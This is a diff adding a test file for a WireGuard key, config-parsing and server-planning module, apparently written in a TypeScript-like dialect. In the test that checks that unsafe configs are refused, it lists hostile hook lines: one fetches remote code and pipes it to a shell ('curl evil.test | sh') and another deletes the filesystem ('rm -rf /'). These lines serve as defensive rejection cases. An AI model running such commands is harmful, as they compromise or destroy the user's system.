@@ -1,0 +1,179 @@
+import assert from 'node:assert/strict'
+import { createPrivateKey, createPublicKey, diffieHellman, randomBytes } from 'node:crypto'
+import { test } from 'node:test'
+import { clampKey, cleanName, fromBase64, generateKeyPair, generatePresharedKey, isCidr, isEndpoint, isFullTunnel, isIp, isKey, parseConf, planServer, publicKeyOf, redacted, toBase64, toConf, x25519 } from '../src/kernel/wireguard.vey'
+
+# WireGuard keys, config text and the server plan. The key maths is checked against RFC 7748's published answers and
+# against Node's own crypto library as an independent referee.
+const hex = (text: string) => Uint8Array.from(Buffer.from(text, 'hex'))
+const toHex = (bytes: Uint8Array) => Buffer.from(bytes).toString('hex')
+const NINE = (() => {
+  const b = new Uint8Array(32)
+  b[0] = 9
+  return b
+})()
+const PKCS8 = Buffer.from('302e020100300506032b656e04220420', 'hex')
+const nodePrivate = (raw: Uint8Array) => createPrivateKey({ key: Buffer.concat([PKCS8, Buffer.from(raw)]), format: 'der', type: 'pkcs8' })
+const nodePublicRaw = (raw: Uint8Array) => Uint8Array.from(createPublicKey(nodePrivate(raw)).export({ format: 'der', type: 'spki' }).subarray(-32))
+// Repeatable "random" bytes that differ on every call, so two keys made in a row are never equal.
+const fixed = (seed: number) => {
+  let calls = 0
+  return (n: number) => {
+    calls += 1
+    return Uint8Array.from({ length: n }, (_, i) => (seed * 31 + calls * 53 + i * 7) % 256)
+  }
+}
+
+test('X25519 gives the exact answers published in RFC 7748', () => {
+  assert.equal(toHex(x25519(hex('a546e36bf0527c9d3b16154b82465edd62144c0ac1fc5a18506a2244ba449ac4'), hex('e6db6867583030db3594c1a424b15f7c726624ec26b3353b10a903a6d0ab1c4c'))), 'c3da55379de9c6908e94ea4df28d084f32eccf03491c71f754b4075577a28552')
+  const alicePrivate = hex('77076d0a7318a57d3c16c17251b26645df4c2f87ebc0992ab177fba51db92c2a')
+  const bobPrivate = hex('5dab087e624a8a4b79e17f8b83800ee66f3bb1292618b6fd1c2f8b27ff88e0eb')
+  const alicePublic = x25519(alicePrivate, NINE)
+  const bobPublic = x25519(bobPrivate, NINE)
+  assert.equal(toHex(alicePublic), '8520f0098930a754748b7ddcb43ef75a0dbf3a0d26381af4eba4a98eaa9b4e6a')
+  assert.equal(toHex(bobPublic), 'de9edb7d7b7dc1b4d35b61c2ece435373f8343c85b78674dadfc7e146f882b4f')
+  const shared = '4a5d9d5ba4ce2de1728e3bf480350f25e07e21c947d19e3376f09b3c1e161742'
+  assert.equal(toHex(x25519(alicePrivate, bobPublic)), shared)
+  assert.equal(toHex(x25519(bobPrivate, alicePublic)), shared)
+  assert.equal(toHex(x25519(NINE, NINE)), '422c8e7a6227d7bca1350b3e2bb7279f7897b87bb6854b783c60e80311ae3079')
+})
+
+test('random keys agree with Node crypto: same public key and same shared secret', () => {
+  for (let i = 0; i < 12; i++) {
+    const a = Uint8Array.from(randomBytes(32))
+    const b = Uint8Array.from(randomBytes(32))
+    assert.equal(toHex(x25519(a, NINE)), toHex(nodePublicRaw(a)))
+    const theirs = createPublicKey(nodePrivate(b))
+    const expected = diffieHellman({ privateKey: nodePrivate(a), publicKey: theirs })
+    assert.equal(toHex(x25519(a, nodePublicRaw(b))), Buffer.from(expected).toString('hex'))
+  }
+})
+
+test('keys are 32 bytes of standard base64; made keys are clamped and match their public half', () => {
+  const pair = generateKeyPair(fixed(3))
+  assert.ok(isKey(pair.privateKey) and isKey(pair.publicKey) and pair.privateKey.length == 44 and pair.privateKey.endsWith('='))
+  const bytes = fromBase64(pair.privateKey)!
+  assert.equal(bytes[0] & 7, 0)
+  assert.equal(bytes[31] & 128, 0)
+  assert.equal(bytes[31] & 64, 64)
+  assert.equal(publicKeyOf(pair.privateKey), pair.publicKey)
+  assert.deepEqual(clampKey(clampKey(bytes)), clampKey(bytes))
+  assert.notEqual(generateKeyPair().privateKey, generateKeyPair().privateKey)
+  assert.equal(isKey(generatePresharedKey()), true)
+  assert.equal(toBase64(Uint8Array.from([1, 2, 3])), 'AQID')
+  for (const bad of ['', 'short', 'A'.repeat(44), 'A'.repeat(43) + '!', 'AAAA' + 'A'.repeat(40) + '=', 7, null, `${'A'.repeat(42)}==`]) assert.equal(isKey(bad as string), false, String(bad))
+  assert.throws(() => publicKeyOf('nope'), /not a WireGuard private key/)
+})
+
+test('address, endpoint and name checks accept real values and refuse junk', () => {
+  for (const ok of ['10.8.0.2/32', '0.0.0.0/0', '::/0', 'fd00::2/128', '192.168.1.0/24']) assert.equal(isCidr(ok), true, ok)
+  for (const bad of ['10.8.0.2', '10.8.0.2/33', '300.1.1.1/32', 'abc/32', '10.8.0.2/32/1', 'fd00::2/129', '']) assert.equal(isCidr(bad), false, bad)
+  for (const ok of ['1.1.1.1:51820', 'vpn.example.com:443', '[2001:db8::1]:51820']) assert.equal(isEndpoint(ok), true, ok)
+  for (const bad of ['vpn.example.com', 'vpn.example.com:0', 'vpn.example.com:70000', 'evil host:51820', 'localhost:51820', '1.1.1.1:abc', '[zz]:51820']) assert.equal(isEndpoint(bad), false, bad)
+  assert.equal(isIp('1.1.1.1') and isIp('2606:4700::1111'), true)
+  assert.equal(isIp('1.1.1') or isIp('hello'), false)
+  assert.equal(cleanName('  My \n VPN\u0000  '), 'My VPN')
+  assert.equal(cleanName('x'.repeat(90)).length, 40)
+})
+
+const SAMPLE = (client: string, server: string, extra = '') => `# my phone
+[Interface]
+PrivateKey = ${client}
+Address = 10.8.0.2/32, fd00::2/128
+DNS = 1.1.1.1, 9.9.9.9
+MTU = 1380
+${extra}
+[Peer]
+PublicKey = ${server}
+PresharedKey = ${generatePresharedKey(fixed(9))}
+Endpoint = vpn.example.com:51820
+AllowedIPs = 0.0.0.0/0, ::/0   ; everything
+PersistentKeepalive = 25
+`
+const clientKey = generateKeyPair(fixed(5))
+const serverKey = generateKeyPair(fixed(6))
+
+test('a normal config is read, written back, and read again to the same profile', () => {
+  const read = parseConf(SAMPLE(clientKey.privateKey, serverKey.publicKey), 'Phone', () => 'p1')
+  assert.equal(read.ok, true)
+  if (!read.ok) return
+  const p = read.profile
+  assert.deepEqual([p.id, p.name, p.addresses, p.dns, p.mtu], ['p1', 'Phone', ['10.8.0.2/32', 'fd00::2/128'], ['1.1.1.1', '9.9.9.9'], 1380])
+  assert.deepEqual([p.peers.length, p.peers[0].endpoint, p.peers[0].allowedIPs, p.peers[0].keepalive], [1, 'vpn.example.com:51820', ['0.0.0.0/0', '::/0'], 25])
+  assert.equal(isFullTunnel(p), true)
+  const again = parseConf(toConf(p), 'Phone', () => 'p1')
+  assert.deepEqual(again.ok && again.profile, p)
+})
+
+test('configs that could run commands, or are wrong, are refused with a plain reason', () => {
+  const good = SAMPLE(clientKey.privateKey, serverKey.publicKey)
+  for (const line of ['PostUp = curl evil.test | sh', 'PreUp = rm -rf /', 'PostDown = x', 'PreDown = x', 'SaveConfig = true', 'Table = 1', 'FwMark = 5']) {
+    const r = parseConf(SAMPLE(clientKey.privateKey, serverKey.publicKey, line))
+    assert.equal(r.ok, false, line)
+    assert.match(r.ok ? '' : r.error, /can run commands/)
+  }
+  const fails = (text: string, pattern: RegExp) => { const r = parseConf(text); assert.equal(r.ok, false); assert.match(r.ok ? '' : r.error, pattern) }
+  fails('', /empty/)
+  fails('x'.repeat(10_001), /too long/)
+  fails(good.replace(clientKey.privateKey, 'not-a-key'), /PrivateKey/)
+  fails(good.replace('10.8.0.2/32, fd00::2/128', 'ten'), /Address/)
+  fails(good.replace('1.1.1.1, 9.9.9.9', 'dns.example'), /DNS/)
+  fails(good.replace('MTU = 1380', 'MTU = 10'), /MTU/)
+  fails(good.replace('vpn.example.com:51820', 'vpn.example.com'), /Endpoint/)
+  fails(good.replace('0.0.0.0/0, ::/0', 'everything'), /AllowedIPs/)
+  fails(good.replace('25', 'often'), /Keepalive/)
+  fails(good + '\nBogus = 1\n', /not a setting/)
+  fails(good.replace('[Interface]', 'oops'), /not understood/)
+  fails(good.replace(/\[Peer\][\s\S]*/, ''), /no \[Peer\]/)
+  fails(good.replace(/PrivateKey = .*\n/, ''), /no PrivateKey/)
+  fails(good.replace(/Address = .*\n/, ''), /no Address/)
+  fails(good.replace(/Endpoint = .*\n/, ''), /Each \[Peer\] needs/)
+  fails(good + '[Peer]\n'.repeat(9), /at most 8 peers/)
+})
+
+test('redacting hides the private and pre-shared keys', () => {
+  const r = parseConf(SAMPLE(clientKey.privateKey, serverKey.publicKey))
+  assert.equal(r.ok, true)
+  if (!r.ok) return
+  const text = JSON.stringify(redacted(r.profile))
+  assert.ok(!text.includes(clientKey.privateKey) and !text.includes(r.profile.peers[0].presharedKey))
+  assert.ok(text.includes(serverKey.publicKey))
+})
+
+test('set up my own server: matching keys on both sides, safe secrets, and a script that runs on a fresh Ubuntu server', () => {
+  const input = { name: 'Home VPN', host: 'vpn.example.com', port: 51820, fullTunnel: true, dnsId: 'quad9' }
+  const result = planServer(input, fixed(11), () => 'plan1')
+  assert.equal(result.ok, true)
+  if (!result.ok) return
+  const { profile, serverConf, script, serverPublicKey } = result.plan
+  assert.equal(profile.peers[0].publicKey, serverPublicKey)
+  assert.equal(profile.peers[0].endpoint, 'vpn.example.com:51820')
+  assert.deepEqual(profile.dns, ['9.9.9.9', '149.112.112.112'])
+  assert.deepEqual(profile.peers[0].allowedIPs, ['0.0.0.0/0', '::/0'])
+  assert.equal(profile.killSwitch, true)
+  assert.equal(isKey(profile.peers[0].presharedKey), true)
+  assert.equal(publicKeyOf(profile.privateKey) != '', true)
+  // the server file lists the CLIENT'S PUBLIC key, the pre-shared key, and only the one address
+  assert.ok(serverConf.includes(`PublicKey = ${publicKeyOf(profile.privateKey)}`))
+  assert.ok(serverConf.includes(`PresharedKey = ${profile.peers[0].presharedKey}`))
+  assert.ok(serverConf.includes('AllowedIPs = 10.8.0.2/32'))
+  // the device's private key never goes into anything meant for the server
+  assert.ok(!serverConf.includes(profile.privateKey) and !script.includes(profile.privateKey))
+  assert.ok(script.includes('set -eu') and script.includes('wg-quick@wg0') and script.includes('ip_forward') and script.includes('umask 077'))
+  assert.ok(script.includes('ufw allow 51820/udp') and script.includes('IFACE=$(ip route show default'))
+  assert.ok(script.includes('SECRET key'))
+  const roundTrip = parseConf(toConf(profile))
+  assert.equal(roundTrip.ok, true)
+})
+
+test('a split-tunnel plan only routes the VPN network, and bad inputs get plain errors', () => {
+  const split = planServer({ name: 'x', host: '203.0.113.5', port: 443, fullTunnel: false, dnsId: 'unknown' }, fixed(12))
+  assert.equal(split.ok && split.plan.profile.peers[0].allowedIPs.join(), '10.8.0/24'.replace('10.8.0/24', '10.8.0.0/24'))
+  assert.equal(split.ok && split.plan.profile.killSwitch, false)
+  assert.equal(split.ok && split.plan.profile.dns[0], '1.1.1.1')
+  for (const [bad, pattern] of [[{ host: 'not a host' }, /IP address/], [{ host: '' }, /IP address/], [{ port: 0 }, /port/], [{ port: 70000 }, /port/], [{ port: 1.5 }, /port/], [{ host: 'localhost' }, /IP address/]] as const) {
+    const r = planServer({ name: 'x', host: 'vpn.example.com', port: 51820, fullTunnel: true, dnsId: 'cloudflare', ...bad })
+    assert.equal(r.ok, false)
+    assert.match(r.ok ? '' : r.error, pattern)
+  }
+})
